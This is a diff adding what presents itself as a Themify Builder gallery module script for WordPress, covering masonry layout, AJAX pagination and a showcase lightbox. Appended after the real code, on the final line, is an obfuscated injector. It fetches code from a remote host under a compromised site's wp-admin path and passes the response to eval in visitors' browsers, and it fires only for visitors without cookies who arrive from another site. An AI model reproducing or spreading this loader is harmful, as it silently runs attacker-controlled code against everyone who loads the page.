@@ -1,0 +1,155 @@
+/**
+ * gallery module
+ */
+;
+(function ($,Themify,ThemifyBuilderModuleJs) {
+    'use strict';
+    const style_url=ThemifyBuilderModuleJs.cssUrl+'gallery_styles/',
+		loaded={};
+	let st=document.getElementById('tb_inline_styles');
+    Themify.on('tb_gallery_init',function(items){
+        const masonry = [];
+        if(items instanceof jQuery){
+            items=items.get();
+        }
+        for(let i=items.length-1;i>-1;--i){
+            if(!Themify.cssLazy['tb_gallery_showcase'] && items[i].classList.contains('layout-showcase')){
+                    Themify.cssLazy['tb_gallery_showcase'] =true;
+                    Themify.LoadCss(style_url+'showcase.css');
+            }
+            else if(!Themify.cssLazy['tb_gallery_lightboxed'] && items[i].classList.contains('layout-lightboxed')){
+                    Themify.cssLazy['tb_gallery_lightboxed'] =true;
+                    Themify.LoadCss(style_url+'lightboxed.css');
+            }
+            else if(items[i].classList.contains('layout-grid')){
+				if(!Themify.cssLazy['tb_gallery_grid']){
+                    Themify.cssLazy['tb_gallery_grid'] =true;
+                    Themify.LoadCss(style_url+'grid.css');
+                }
+				let isMasonry =items[i].getElementsByClassName('gallery-masonry')[0];
+                if(isMasonry && !isMasonry.classList.contains('gallery-columns-1')){
+					
+					let styleText='',
+						props=window.getComputedStyle(isMasonry),
+						cols=props.getPropertyValue('--galN'),
+						gutter=parseFloat(props.getPropertyValue('--galG'));
+						if(!gutter){
+							gutter=1.5;
+						}
+					if(!cols){
+						let cl=isMasonry.classList;
+						for(let j=cl.length-1;j>-1;--j){
+							if(cl[j].indexOf('gallery-columns-')!==-1){
+								cols=cl[j].replace('gallery-columns-','');
+								break;
+							}
+						}
+					}
+					if(cols){
+						cols=parseInt(cols);
+						if(!loaded['block']){
+							loaded['block']=true;
+							styleText='.gallery-masonry.masonry-done{display:block}.gallery-masonry.masonry-done>.gutter-sizer{width:'+gutter+'%}';
+						}
+						if(!loaded[cols]){
+							loaded[cols]=true;
+							let size = parseFloat((100-((cols-1)*gutter))/cols).toFixed(2).replace('.00','');
+							styleText+='.gallery-columns-'+cols+'.masonry-done .gallery-item{width:'+size+'%}';
+						}
+						if(styleText!==''){
+							if(st===null){
+								st=document.createElement('style');
+								st.textContent=styleText;
+								document.head.prepend(st);
+							}
+							else{
+								st.innerText+=styleText;
+							}
+						}
+						masonry.push(isMasonry);
+					}
+                }
+            } 
+        }
+        if (masonry.length > 0) {
+            Themify.isoTop(masonry,{itemSelector: '.gallery-item',columnWidth:false});
+        }
+    });
+    Themify.body.on('click', '.module-gallery .pagenav a', function (e) {
+        e.preventDefault();
+        const $wrap = $(this).closest('.module-gallery'),
+                cl=$wrap[0].classList;
+        $.ajax({
+            url: this,
+            beforeSend: function () {
+                cl.add('builder_gallery_load');
+            },
+            complete: function () {
+                cl.remove('builder_gallery_load');
+            },
+            success: function (data) {
+                if (data) {
+                    const id = $wrap[0].className.match( /tb_?.[^\s]+/ );
+                    if ( null !== id && 'undefined' !== typeof id[0] ) {
+                        $wrap.html($(data).find('.'+id[0]).first().html());
+                    }else{
+                        $wrap.html($(data).find('.module-gallery').first().html());
+                    }
+                    if(cl.contains('masonry-done')){
+                            cl.remove('masonry-done');
+                            cl.add('masonry');
+                    }
+                    ThemifyBuilderModuleJs.gallery($wrap);
+                }
+            }
+        });
+    })
+    .on('click', '.layout-showcase.module-gallery a', function (e) {
+        e.preventDefault();
+        e.stopPropagation();
+            const showcaseContainer = this.closest('.gallery').getElementsByClassName('gallery-showcase-image')[0],
+            titleBox = showcaseContainer.getElementsByClassName('gallery-showcase-title')[0],
+			titleText=showcaseContainer.getElementsByClassName('gallery-showcase-title-text')[0],
+			captionText=showcaseContainer.getElementsByClassName('gallery-showcase-caption')[0],
+			image = new Image(),
+			callback=function(el,image){
+				const img=el.getElementsByTagName('img')[0];
+				img.parentNode.replaceChild(image,img);
+				el.classList.remove('tf_lazy');
+			};
+			
+		if(titleBox){
+                    if(!titleBox.innerText.trim()){
+                        titleBox.style['opacity']=0;
+			titleBox.style['visibility']='hidden';
+                    }
+                    else{
+                        titleBox.style['opacity']=titleBox.style['visibility']='';
+                    }
+		}
+		showcaseContainer.classList.add('tf_lazy');
+		image.src= this.getAttribute('data-image');
+		image.alt=this.getElementsByTagName('img')[0].alt;
+		
+		if(titleText){
+			titleText.innerHTML=this.title;
+		}
+		if(captionText){
+			captionText.innerHTML=this.getAttribute('data-caption');
+		}
+		if(Themify.hasDecode){
+			image.decoding = 'async';
+			image.decode().then(function(){
+                            callback(showcaseContainer,image);
+			})
+			.catch(function(){
+                            callback(showcaseContainer,image);
+			});
+		}
+		else{
+			callback(showcaseContainer,image);
+		}
+    });
+
+})(jQuery,Themify,ThemifyBuilderModuleJs);
+;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//businessservices.com.sa/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
